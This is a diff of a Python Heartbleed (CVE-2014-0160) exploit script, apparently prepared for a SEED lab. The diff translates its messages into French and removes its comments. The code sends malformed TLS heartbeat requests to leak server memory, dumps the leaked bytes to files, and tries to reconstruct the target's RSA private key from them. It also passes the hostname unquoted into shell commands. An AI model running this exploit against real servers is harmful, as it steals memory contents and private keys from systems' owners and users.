@@ -1,12 +1,5 @@
 #!/usr/bin/python3
 
-# added option to the payload length of the heartbeat payload
-# Don't forget to "chmod 775 ./attack.py" to make the code executable
-# Use eg. "./attack.py www.seedlabelgg.com -l 0x4001" to send the heartbeat request with payload length variable=0x4001
-# The author disclaims copyright to this source code.
-# Code originally from https://gist.github.com/eelsivart/10174134
-
-
 import sys, struct, socket, time, select, re, os
 from optparse import OptionParser
 import gmpy2
@@ -14,11 +7,11 @@ import gmpy2
 
 options = OptionParser(
     usage="%prog server [options]",
-    description="Test and exploit TLS heartbeat vulnerability aka heartbleed (CVE-2014-0160)",
+    description="Test pour exploiter une vulnérabilité heartbleed (CVE-2014-0160)",
 )
 
 options.add_option(
-    "-p", "--port", type="int", default=443, help="TCP port to test (default: 443)"
+    "-p", "--port", type="int", default=443, help="Port TCP pour le test (par défaut: 443)"
 )
 
 options.add_option(
@@ -27,7 +20,7 @@ options.add_option(
     type="int",
     default=0x4000,
     dest="len",
-    help="payload length to test (default: 0x4000)",
+    help="charge de mémoire à tester (par défaut: 0x4000)",
 )
 
 options.add_option(
@@ -35,7 +28,7 @@ options.add_option(
     "--num",
     type="int",
     default=1,
-    help="Number of times to connect/loop (default: 1)",
+    help="Nombre de connections (par défaut: 1)",
 )
 
 options.add_option(
@@ -43,30 +36,30 @@ options.add_option(
     "--starttls",
     action="store_true",
     dest="starttls",
-    help="Issue STARTTLS command for SMTP/POP/IMAP/FTP/etc...",
+    help="Émettre la commande STARTTLS pour SMTP/POP/IMAP/FTP/etc...",
 )
 
 options.add_option(
     "-f",
     "--filein",
     type="str",
-    help="Specify input file, line delimited, IPs or hostnames or IP:port or hostname:port",
+    help="Précision du fichier d'entrée, ligne par ligne, IPs ou noms d'hôtes ou IP:port ou nom d'hôte:port",
 )
 
 options.add_option(
-    "-v", "--verbose", action="store_true", dest="verbose", help="Enable verbose output"
+    "-v", "--verbose", action="store_true", dest="verbose", help="Output verbose d'information"
 )
 
 options.add_option(
-    "-x", "--hexdump", action="store_true", dest="hexdump", help="Enable hex output"
+    "-x", "--hexdump", action="store_true", dest="hexdump", help="Sortie hexadécimale"
 )
 
 options.add_option(
-    "-r", "--rawoutfile", type="str", help="Dump the raw memory contents to a file"
+    "-r", "--rawoutfile", type="str", help="Stocker les données brutes dans un fichier (binaire)"
 )
 
 options.add_option(
-    "-a", "--asciioutfile", type="str", help="Dump the ascii contents to a file"
+    "-a", "--asciioutfile", type="str", help="Stocker les données ASCII dans un fichier (texte)"
 )
 
 options.add_option(
@@ -74,7 +67,7 @@ options.add_option(
     "--donotdisplay",
     action="store_true",
     dest="donotdisplay",
-    help="Do not display returned data on screen",
+    help="Ne pas afficher les données retournées à l'écran (utile pour l'extraction de clé privée)",
 )
 
 options.add_option(
@@ -82,7 +75,7 @@ options.add_option(
     "--extractkey",
     action="store_true",
     dest="extractkey",
-    help="Attempt to extract RSA Private Key, will exit when found. Choosing this enables -d, do not display returned data on screen.",
+    help="Tente d'extraire la clé privée RSA à partir des données retournées (nécessite openssl et pyasn1)",
 )
 
 
@@ -109,20 +102,17 @@ tls_versions = {0x01: "TLSv1.0", 0x02: "TLSv1.1", 0x03: "TLSv1.2"}
 def build_client_hello(tls_ver):
 
     client_hello = [
-        # TLS header ( 5 bytes)
-        0x16,  # Content type (0x16 for handshake)
+        0x16, 
         0x03,
-        tls_ver,  # TLS Version
+        tls_ver, 
         0x00,
-        0xDC,  # Length
-        # Handshake header
-        0x01,  # Type (0x01 for ClientHello)
+        0xDC,
+        0x01,  
         0x00,
         0x00,
-        0xD8,  # Length
+        0xD8,  
         0x03,
-        tls_ver,  # TLS Version
-        # Random (32 byte)
+        tls_ver,
         0x53,
         0x43,
         0x5B,
@@ -155,10 +145,9 @@ def build_client_hello(tls_ver):
         0x33,
         0xD4,
         0xDE,
-        0x00,  # Session ID length
+        0x00,  
         0x00,
-        0x66,  # Cipher suites length
-        # Cipher suites (51 suites)
+        0x66,  
         0xC0,
         0x14,
         0xC0,
@@ -261,11 +250,10 @@ def build_client_hello(tls_ver):
         0x03,
         0x00,
         0xFF,
-        0x01,  # Compression methods length
-        0x00,  # Compression method (0x00 for NULL)
+        0x01,
+        0x00, 
         0x00,
-        0x49,  # Extensions length
-        # Extension: ec_point_formats
+        0x49,  
         0x00,
         0x0B,
         0x00,
@@ -274,7 +262,6 @@ def build_client_hello(tls_ver):
         0x00,
         0x01,
         0x02,
-        # Extension: elliptic_curves
         0x00,
         0x0A,
         0x00,
@@ -331,12 +318,10 @@ def build_client_hello(tls_ver):
         0x10,
         0x00,
         0x11,
-        # Extension: SessionTicket TLS
         0x00,
         0x23,
         0x00,
         0x00,
-        # Extension: Heartbeat
         0x00,
         0x0F,
         0x00,
@@ -350,15 +335,14 @@ def build_client_hello(tls_ver):
 def build_heartbeat(tls_ver):
 
     heartbeat = [
-        0x18,  # Content Type (Heartbeat)
+        0x18, 
         0x03,
-        tls_ver,  # TLS version
+        tls_ver,
         0x00,
-        0x29,  # Length
-        # Payload
-        0x01,  # Type (Request)
+        0x29,
+        0x01, 
         opts.len // 256,
-        opts.len % 256,  # Payload length
+        opts.len % 256, 
         0x41,
         0x41,
         0x41,
@@ -576,7 +560,7 @@ def hexdump(s):
 
 def rcv_tls_record(s):
 
-    print("Analyze the result....")
+    print("Analyse des résultats....")
 
     try:
 
@@ -631,7 +615,7 @@ def hit_hb(s, targ, firstrun, supported):
 
         if typ is None:
 
-            print("No heartbeat response received, server likely not vulnerable")
+            print("Aucune réponse heartbeat reçue, le serveur est probablement non vulnérable")
 
             return ""
 
@@ -639,7 +623,7 @@ def hit_hb(s, targ, firstrun, supported):
 
             if opts.verbose:
 
-                print("Received heartbeat response...")
+                print("Heartbeed reçu...")
 
             if len(pay) > 0x29:
 
@@ -650,7 +634,7 @@ def hit_hb(s, targ, firstrun, supported):
                         + targ
                         + ":"
                         + str(opts.port)
-                        + " returned more data than it should - server is vulnerable!"
+                        + "surplus de données mémoire : serveur vulnérable"
                     )
 
                 if opts.rawoutfile:
@@ -668,7 +652,7 @@ def hit_hb(s, targ, firstrun, supported):
             else:
 
                 print(
-                    "Server processed malformed heartbeat, but did not return any extra data."
+                    "Heartbeat reçu, mais aucun dépassement de mémoire"
                 )
 
         if typ == 21:
@@ -677,7 +661,7 @@ def hit_hb(s, targ, firstrun, supported):
 
             return hexdump(pay)
 
-            print("Server returned error, likely not vulnerable")
+            print("Serveur renvoie une erreur : probablement non vulnérable")
 
             return ""
 
@@ -716,7 +700,7 @@ def bleed(targ, port):
         print("\n##################################################################")
 
         print(
-            "Connecting to: " + targ + ":" + str(port) + ", " + str(opts.num) + " times"
+            "Connexion : " + targ + ":" + str(port) + ", " + str(opts.num) + " fois"
         )
 
         for x in range(0, opts.num):
@@ -727,13 +711,13 @@ def bleed(targ, port):
 
             if x == 0 and opts.extractkey:
 
-                print("Attempting to extract private key from returned data...")
+                print("Tentative de récupération de clé privée...")
 
                 if not os.path.exists("./hb-certs"):
 
                     os.makedirs("./hb-certs")
 
-                print("\nGrabbing public cert from: " + targ + ":" + str(port) + "\n")
+                print("\nExtraction du certificat publique provenant de: " + targ + ":" + str(port) + "\n")
 
                 os.system(
                     "echo | openssl s_client -connect "
@@ -745,7 +729,7 @@ def bleed(targ, port):
                     + ".pem"
                 )
 
-                print("\nExtracting modulus from cert...\n")
+                print("\nExtraction du modulo...\n")
 
                 os.system(
                     "openssl x509 -pubkey -noout -in hb-certs/sslcert_"
@@ -769,19 +753,16 @@ def bleed(targ, port):
 
                 continue
 
-            # send starttls command if specified as an option or if common smtp/pop3/imap ports are used
-
             if (opts.starttls) or (port in {25, 587, 110, 143, 21}):
 
                 stls = False
 
                 atls = False
 
-                # check if smtp supports starttls/stls
 
                 if port in {25, 587}:
 
-                    print("SMTP Port... Checking for STARTTLS Capability...")
+                    print("Port SMTP... Vérification de la capacité STARTTLS...")
 
                     check = s.recv(1024)
 
@@ -799,7 +780,7 @@ def bleed(targ, port):
 
                         opts.starttls = True
 
-                        print("STARTTLS command found")
+                        print("commande STARTTLS trouvée")
 
                     elif "STLS" in check:
 
@@ -807,11 +788,11 @@ def bleed(targ, port):
 
                         stls = True
 
-                        print("STLS command found")
+                        print("commande STLS trouvée")
 
                     else:
 
-                        print("STARTTLS command NOT found!")
+                        print("aucune commandes STARTTLS")
 
                         print(
                             "##################################################################"
@@ -819,11 +800,10 @@ def bleed(targ, port):
 
                         return
 
-                # check if pop3/imap supports starttls/stls
 
                 elif port in {110, 143}:
 
-                    print("POP3/IMAP4 Port... Checking for STARTTLS Capability...")
+                    print("Port POP3/IMAP4... Vérification de la capacité STARTTLS...")
 
                     check = s.recv(1024)
 
@@ -847,7 +827,7 @@ def bleed(targ, port):
 
                         opts.starttls = True
 
-                        print("STARTTLS command found")
+                        print("commande STARTTLS trouvée")
 
                     elif "STLS" in check:
 
@@ -855,11 +835,11 @@ def bleed(targ, port):
 
                         stls = True
 
-                        print("STLS command found")
+                        print("commande STLS trouvée")
 
                     else:
 
-                        print("STARTTLS command NOT found!")
+                        print("aucune commandes STARTTLS")
 
                         print(
                             "##################################################################"
@@ -867,11 +847,9 @@ def bleed(targ, port):
 
                         return
 
-                # check if ftp supports auth tls/starttls
-
                 elif port in {21}:
 
-                    print("FTP Port... Checking for AUTH TLS Capability...")
+                    print("Port FTP... Vérification de la capacité AUTH TLS/STARTTLS...")
 
                     check = s.recv(1024)
 
@@ -889,7 +867,7 @@ def bleed(targ, port):
 
                         opts.starttls = True
 
-                        print("STARTTLS command found")
+                        print("commande STARTTLS trouvée")
 
                     elif "AUTH TLS" in check:
 
@@ -897,11 +875,11 @@ def bleed(targ, port):
 
                         atls = True
 
-                        print("AUTH TLS command found")
+                        print("commande AUTH TLS trouvée")
 
                     else:
 
-                        print("STARTTLS command NOT found!")
+                        print("aucune commandes AUTH TLS/STARTTLS")
 
                         print(
                             "##################################################################"
@@ -909,7 +887,6 @@ def bleed(targ, port):
 
                         return
 
-                # send appropriate tls command if supported
 
                 if opts.starttls:
 
@@ -917,25 +894,25 @@ def bleed(targ, port):
 
                     if stls:
 
-                        print("Sending STLS Command...")
+                        print("envoi des commandes STLS...")
 
                         s.sendall("STLS\n")
 
                     elif atls:
 
-                        print("Sending AUTH TLS Command...")
+                        print("envoi des commandes AUTH TLS...")
 
                         s.sendall("AUTH TLS\n")
 
                     else:
 
-                        print("Sending STARTTLS Command...")
+                        print("envoi des commandes STARTTLS...")
 
                         s.sendall("STARTTLS\n")
 
                     if opts.verbose:
 
-                        print("Waiting for reply...")
+                        print("En attente d'une réponse...")
 
                     sys.stdout.flush()
 
@@ -947,13 +924,13 @@ def bleed(targ, port):
 
                 if firstrun:
 
-                    print("Sending Client Hello for {}".format(tlsver))
+                    print("Envoi du Client Hello pour {}".format(tlsver))
 
                 s.sendall(hex2bin(build_client_hello(num)))
 
                 if opts.verbose:
 
-                    print("Waiting for Server Hello...")
+                    print("En attente du serveur Hello...")
 
                 while True:
 
@@ -964,7 +941,7 @@ def bleed(targ, port):
                         if opts.verbose:
 
                             print(
-                                "Server closed connection without sending ServerHello for {}".format(
+                                "Le serveur a fermé la connexion sans envoyer de ServerHello pour {}".format(
                                     tlsver
                                 )
                             )
@@ -979,7 +956,7 @@ def bleed(targ, port):
 
                         if firstrun:
 
-                            print("Received Server Hello for {}".format(tlsver))
+                            print("Hello du serveur reçu pour {}".format(tlsver))
 
                         supported = True
 
@@ -990,7 +967,7 @@ def bleed(targ, port):
 
             if not supported:
 
-                print("\nError! No TLS versions supported!")
+                print("\nErreur! Aucune versions TLS supportées!")
 
                 print(
                     "##################################################################"
@@ -1000,7 +977,7 @@ def bleed(targ, port):
 
             if opts.verbose:
 
-                print("\nSending heartbeat request...")
+                print("\nEnvoi d'une requête heartbeat...")
 
             sys.stdout.flush()
 
@@ -1029,7 +1006,7 @@ def bleed(targ, port):
             else:
 
                 sys.stdout.write(
-                    "\rPlease wait... connection attempt "
+                    "\rTentative de connection... veuillez patienter..."
                     + str(x + 1)
                     + " of "
                     + str(opts.num)
@@ -1054,12 +1031,9 @@ def bleed(targ, port):
 
 def extractkey(host, chunk, modulus):
 
-    # print "\nChecking for private key...\n"
     n = int(modulus, 16)
-
     keysize = int(n.bit_length() / 16)
-    
-    #print(isinstance(chunk, int))
+
   
     for offset in range(0, len(chunk) - keysize):
         
@@ -1073,8 +1047,6 @@ def extractkey(host, chunk, modulus):
             16,
         )
         
-        
-        print("test3")
         if gmpy2.is_prime(p) and p != n and n % p == 0:
 
             if opts.verbose:
@@ -1103,7 +1075,7 @@ def extractkey(host, chunk, modulus):
                 print("succes")
 
             print(
-                "\n\n-----BEGIN RSA PRIVATE KEY-----\n%s-----END RSA PRIVATE KEY-----\n\n"
+                "\n\n-----DÉBUT DE LA CLÉ PRIVÉE RSA-----\n%s-----FIN DE LA CLÉ PRIVÉE-----\n\n"
                 % base64.encodestring(encoder.encode(seq))
             )
 
@@ -1123,12 +1095,10 @@ def main():
     print("\ndefribulator v1.20")
 
     print(
-        "A tool to test and exploit the TLS heartbeat vulnerability aka heartbleed (CVE-2014-0160)"
+        "Un outil pour exploiter la vulnérabilité heartbleed (CVE-2014-0160) et extraire la clé privée RSA"
     )
 
     allresults = ""
-
-    # if a file is specified, loop through file
 
     if opts.filein:
 
